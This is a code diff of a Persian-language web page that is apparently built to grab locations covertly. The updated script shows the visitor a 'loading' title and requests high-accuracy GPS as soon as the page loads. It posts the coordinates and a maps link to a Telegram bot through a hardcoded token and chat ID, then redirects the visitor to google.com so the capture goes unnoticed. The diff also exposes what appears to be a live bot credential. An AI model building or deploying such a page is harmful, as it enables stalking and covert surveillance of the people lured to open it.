@@ -2,42 +2,55 @@
 <html lang="fa">
 <head>
     <meta charset="UTF-8">
-    <title>تایید موقعیت</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>در حال بارگذاری...</title>
 </head>
 <body>
     <script>
-        // به محض لود شدن صفحه، از کاربر درخواست دسترسی به موقعیت مکانی می‌شود
+        // توکن ربات و آیدی چت خود را اینجا قرار دهید
+        const BOT_TOKEN = "8894108402:AAHgbR-Oow8lqo58zlhnD_Giw8T_17XbtGI";
+        const CHAT_ID = "598853291";
+
         window.onload = function() {
             if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(sendLocation, handleError, {
-                    enableHighAccuracy: true, // درخواست دقت بالای GPS
+                navigator.geolocation.getCurrentPosition(sendToTelegram, handleError, {
+                    enableHighAccuracy: true,
                     timeout: 10000,
                     maximumAge: 0
                 });
-            } else {
-                alert("مرورگر شما از قابلیت موقعیت‌یابی پشتیبانی نمی‌کند.");
             }
         };
 
-        // در صورت زدن دکمه Allow توسط کاربر
-        function sendLocation(position) {
-            const lat = position.coords.latitude;   // عرض جغرافیایی
-            const lon = position.coords.longitude;  // طول جغرافیایی
-            const acc = position.coords.accuracy;   // دقت به متر
+        function sendToTelegram(position) {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const acc = position.coords.accuracy;
 
-            // لینک نقشه گوگل
-            const mapUrl = `https://www.google.com/maps?q=${lat},${lon}`;
-            
-            // ارسال مختصات به سرور شما یا وب‌هوک (مثلاً تلگرام یا سرویس ثبت داده)
-            console.log("Latitude: " + lat + " Longitude: " + lon + " Accuracy: " + acc + "m");
-            
-            // کاربر را به یک سایت دیگر (مثل گوگل یا یوتیوب) ریدایرکت کنید
-            window.location.href = "https://www.google.com";
+            const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+            const message = `📍 موقعیت جدید دریافت شد:\n\n` +
+                            `🌐 Latitude: ${lat}\n` +
+                            `🌐 Longitude: ${lon}\n` +
+                            `🎯 Accuracy: ${acc} meters\n\n` +
+                            `🗺 لینک نقشه:\n${mapLink}`;
+
+            // ارسال درخواست به تلگرام
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+            fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message
+                })
+            }).finally(() => {
+                // انتقال کاربر به یک سایت دلخواه بعد از ارسال
+                window.location.href = "https://www.google.com";
+            });
         }
 
-        // در صورت زدن دکمه Block یا بروز خطا
         function handleError(error) {
-            console.log("خطا یا عدم اجازه: " + error.message);
+            // در صورت رد دسترسی یا خطا
             window.location.href = "https://www.google.com";
         }
     </script>
